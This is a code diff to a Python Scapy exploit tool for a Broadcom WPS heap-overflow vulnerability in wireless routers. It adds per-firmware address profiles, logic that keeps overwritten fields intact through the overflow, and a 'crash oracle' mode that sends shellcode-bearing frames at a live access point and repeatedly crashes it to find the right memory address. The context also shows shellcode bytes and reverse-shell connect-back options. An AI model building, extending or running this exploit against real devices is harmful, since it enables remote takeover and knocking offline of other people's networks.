@@ -6,17 +6,33 @@ Based on: Quentin Kaiser's WPSplinter research (broadcom-wps)
 """
 
 import argparse
+import json
+import os
 import struct
 import sys
 import time
-import os
 
 try:
     from scapy.all import (
-        RadioTap, Dot11, Dot11Auth, Dot11AssoReq, Dot11AssoResp,
-        Dot11ProbeReq, Dot11ProbeResp, Dot11Elt, Dot11Deauth,
-        LLC, SNAP, Raw, sendp, sniff, conf, AsyncSniffer,
-        Dot11Beacon, EAPOL, EAP,
+        EAP,
+        EAPOL,
+        LLC,
+        SNAP,
+        AsyncSniffer,
+        Dot11,
+        Dot11AssoReq,
+        Dot11AssoResp,
+        Dot11Auth,
+        Dot11Beacon,
+        Dot11Deauth,
+        Dot11Elt,
+        Dot11ProbeReq,
+        Dot11ProbeResp,
+        RadioTap,
+        Raw,
+        conf,
+        sendp,
+        sniff,
     )
     try:
         from scapy.all import Dot11FCS
@@ -78,6 +94,167 @@ RCE_FAKE_LEVEL2   = 0x00438624   # Level2 fake struct at payload[0x202] (aligned
 RCE_OVERFLOW_A0   = 34           # frag2 overflow offset for STA+0x1044 ($a0 source)
 RCE_OVERFLOW_FUNC = 38           # frag2 overflow offset for STA+0x1048 (ap_eap_sm func ptr)
 RCE_OVERFLOW_TICK = 42           # frag2 overflow offset for STA+0x104c (tick handler func ptr)
+
+# Frag-2 preservation (per-firmware, from profile frag2_preserve): payload
+# offsets the overflow must restore because the reassembler re-reads them
+# after the copy (e.g. DGN2200v4 reloads the STA pointer from the ctx slot)
+PRESERVE_LIST = []
+PRESERVE_VALUES = {
+    # resolved at fragment-build time against the rebased RCE_* globals
+    "declared_len": lambda: 0xFFFF,
+    "total_len": lambda: 14 + 1024,   # frag1 header + frag1 payload
+    "sta_ptr": lambda: RCE_STA_ADDR,
+}
+
+
+# ============================================================
+# Profile support (wpsplinter-ng): per-firmware address sets
+# ============================================================
+
+def load_profile(path):
+    """Load a wpsplinter-ng profile JSON; return dict or exit."""
+    try:
+        with open(path) as f:
+            profile = json.load(f)
+    except (OSError, ValueError) as e:
+        print(f"[!] Cannot load profile {path}: {e}")
+        sys.exit(1)
+    if profile.get("schema") != "wpsplinter-ng-profile/1":
+        print(f"[!] {path}: not a wpsplinter-ng profile/1")
+        sys.exit(1)
+    return profile
+
+
+def profile_candidates(profile):
+    """Extract buffer-address candidates (exec-segment refs preferred)."""
+    cands = []
+    for b in profile.get("binaries", []):
+        for c in b.get("buffer_candidates", []):
+            off = c.get("lib_offset", 0)
+            if 0x400000 <= off <= 0x7FFFFFFF:
+                cands.append(off)
+    verified = profile.get("exploit", {}).get("buffer_addr")
+    if verified:
+        cands = [verified] + [c for c in cands if c != verified]
+    return sorted(set(cands))
+
+
+def apply_buffer_addr(buf_addr):
+    """
+    Rebase all RCE_* module globals onto a candidate buffer address.
+    Struct layout offsets are SDK-family constants (MitraStar-derived);
+    only the base moves between firmware builds.
+    """
+    global RCE_STA_ADDR, RCE_BUF_ADDR, RCE_DATA_ADDR, RCE_SC_ADDR
+    global RCE_FAKE_STRUCT, RCE_FAKE_LEVEL2
+    sta = buf_addr - REASSEMBLY_BUF_OFFSET
+    RCE_STA_ADDR = sta & 0xFFFFFFFF
+    RCE_BUF_ADDR = buf_addr & 0xFFFFFFFF
+    RCE_DATA_ADDR = (buf_addr + 14) & 0xFFFFFFFF
+    RCE_SC_ADDR = (buf_addr + 16) & 0xFFFFFFFF
+    RCE_FAKE_STRUCT = (RCE_DATA_ADDR + 0x102) & 0xFFFFFFFF
+    RCE_FAKE_LEVEL2 = (RCE_DATA_ADDR + 0x202) & 0xFFFFFFFF
+
+
+def apply_profile_extras(profile):
+    """Load per-firmware fragment tweaks (frag2_preserve) from the profile."""
+    global PRESERVE_LIST
+    PRESERVE_LIST = list(
+        profile.get("exploit", {}).get("frag2_preserve") or [])
+    if PRESERVE_LIST:
+        desc = ", ".join(f"[{p['off']}]{p['value']}"
+                         for p in PRESERVE_LIST)
+        print(f"[*] Profile: frag2 preserve offsets: {desc}")
+
+
+def ap_alive(interface, bssid, timeout=4.0):
+    """True if the AP is still beaconing (crash oracle primitive)."""
+    if not HAS_SCAPY:
+        return True
+    seen = []
+    target = (bssid or "").lower()
+
+    def _cb(pkt):
+        d = get_dot11(pkt)
+        if d is None:
+            return
+        if d.addr2 and d.addr2.lower() == target and pkt.haslayer(Dot11Beacon):
+            seen.append(1)
+
+    try:
+        sniff(iface=interface, timeout=timeout, prn=_cb, store=0,
+              lfilter=lambda p: p.haslayer(Dot11Beacon))
+    except Exception:
+        pass
+    return bool(seen)
+
+
+def run_oracle(profile, profile_path, args):
+    """
+    Crash oracle: probe each candidate buffer address against the live AP.
+    Correct address  -> mapped static BSS -> benign write, AP stays up
+    Wrong address    -> unmapped KSEG2    -> bus error / reboot (beacons die)
+    Verified address is written back into the profile.
+    """
+    cands = profile_candidates(profile)
+    if not cands:
+        print("[!] Profile has no buffer candidates - run profiler.py first")
+        return False
+
+    print(f"[*] Crash oracle: {len(cands)} candidate(s) against "
+          f"{args.bssid or args.ssid}")
+    if not ap_alive(args.interface, args.bssid, 4.0):
+        print("[!] AP not beaconing - is it up and in range?")
+        return False
+
+    verified = None
+    for cand in cands:
+        apply_buffer_addr(cand)
+        print(f"\n[*] Candidate buffer 0x{RCE_BUF_ADDR:08x} "
+              f"(STA 0x{RCE_STA_ADDR:08x}): probing...")
+        exploit = WPSplinterExploit(
+            interface=args.interface,
+            target_bssid=args.bssid,
+            target_ssid=args.ssid,
+            mode="rce",
+            shellcode=SHELLCODE_CREATEFILE,
+            verbose=False,
+        )
+        try:
+            exploit.run_live()
+        except KeyboardInterrupt:
+            raise
+        except Exception as e:
+            print(f"    [!] probe error: {e}")
+        time.sleep(2)
+        alive = ap_alive(args.interface, args.bssid, 8.0)
+        if alive:
+            print(f"    [+] AP survived -> 0x{RCE_BUF_ADDR:08x} is mapped "
+                  f"(candidate CONFIRMED)")
+            verified = cand
+            break
+        print(f"    [-] AP crashed/rebooted -> 0x{RCE_BUF_ADDR:08x} unmapped")
+        # wait for the AP to come back before next probe
+        print("    [*] Waiting for AP to return...")
+        for _ in range(12):
+            time.sleep(5)
+            if ap_alive(args.interface, args.bssid, 3.0):
+                print("    [+] AP is back")
+                break
+        else:
+            print("[!] AP did not return - aborting oracle")
+            return False
+
+    if verified:
+        profile["exploit"]["buffer_addr"] = verified
+        profile["exploit"]["status"] = "oracle-verified"
+        profile["oracle"]["verified"] = True
+        with open(profile_path, "w") as f:
+            json.dump(profile, f, indent=2)
+        print(f"\n[+] VERIFIED buffer 0x{verified:08x} saved to {profile_path}")
+        return True
+    print("\n[-] No candidate confirmed")
+    return False
 
 SHELLCODE_CREATEFILE = bytes.fromhex(
     "27bdffc0"  # addiu $sp, $sp, -64
@@ -400,11 +577,7 @@ class WPSplinterExploit:
                 elt = elt.payload.getlayer(Dot11Elt)
             if ch is None:
                 return
-            if target_bssid and bssid == target_bssid:
-                result["bssid"] = bssid
-                result["channel"] = ch
-                result["essid"] = essid
-            elif ssid and essid == ssid:
+            if target_bssid and bssid == target_bssid or ssid and essid == ssid:
                 result["bssid"] = bssid
                 result["channel"] = ch
                 result["essid"] = essid
@@ -564,6 +737,15 @@ class WPSplinterExploit:
                 if not overlaps:
                     struct.pack_into(">I", frag2_payload,
                                     1024 + off, 0x00000000)
+        # per-firmware preservation: fields the reassembler re-reads after
+        # the copy must survive the overflow (profile frag2_preserve)
+        for entry in PRESERVE_LIST:
+            getter = PRESERVE_VALUES.get(entry.get("value"))
+            if getter is None:
+                continue
+            off = entry.get("off")
+            if isinstance(off, int) and 0 <= off <= frag2_size - 4:
+                struct.pack_into(">I", frag2_payload, off, getter())
         frag2 = build_eap_wsc_fragment(
             identifier=eap_id, opcode=WSC_MSG,
             flags=0, payload=bytes(frag2_payload),
@@ -1299,8 +1481,12 @@ Examples:
                         help="Target AP ESSID (scans channels 1-13 to find it)")
     parser.add_argument("--interface", "-i", required=True,
                         help="Monitor-mode interface (e.g. wlan0mon)")
-    parser.add_argument("--mode", choices=["analyze", "check", "rce"],
+    parser.add_argument("--mode", choices=["analyze", "check", "rce", "oracle"],
                         default="check")
+    parser.add_argument("--profile", "-p", default=None,
+                        help="wpsplinter-ng profile JSON (per-firmware addresses; "
+                             "generated by profiler.py). Overrides hardcoded "
+                             "MitraStar addresses. Required for --mode oracle.")
     parser.add_argument("--lhost", default=None,
                         help="RCE: reverse shell connect-back IP")
     parser.add_argument("--lport", type=int, default=None,
@@ -1313,6 +1499,29 @@ Examples:
     if args.mode != "analyze" and not args.bssid and not args.ssid:
         parser.error("--bssid (-b) or --ssid (-s) is required "
                      "(except for --mode analyze)")
+
+    # Profile handling: rebase RCE_* onto per-firmware addresses
+    profile = None
+    if args.profile:
+        profile = load_profile(args.profile)
+        verified = profile.get("exploit", {}).get("buffer_addr")
+        if args.mode == "oracle":
+            if not run_oracle(profile, args.profile, args):
+                sys.exit(1)
+            return
+        cands = profile_candidates(profile)
+        if verified:
+            apply_buffer_addr(verified)
+            apply_profile_extras(profile)
+            print(f"[*] Profile: verified buffer 0x{RCE_BUF_ADDR:08x} "
+                  f"(STA 0x{RCE_STA_ADDR:08x})")
+        elif cands and args.mode in ("check", "rce"):
+            apply_buffer_addr(cands[0])
+            apply_profile_extras(profile)
+            print(f"[*] Profile: unverified candidate 0x{RCE_BUF_ADDR:08x} "
+                  f"(run --mode oracle to verify)")
+    elif args.mode == "oracle":
+        parser.error("--mode oracle requires --profile")
 
     if args.mode == "analyze":
         exploit = WPSplinterExploit(
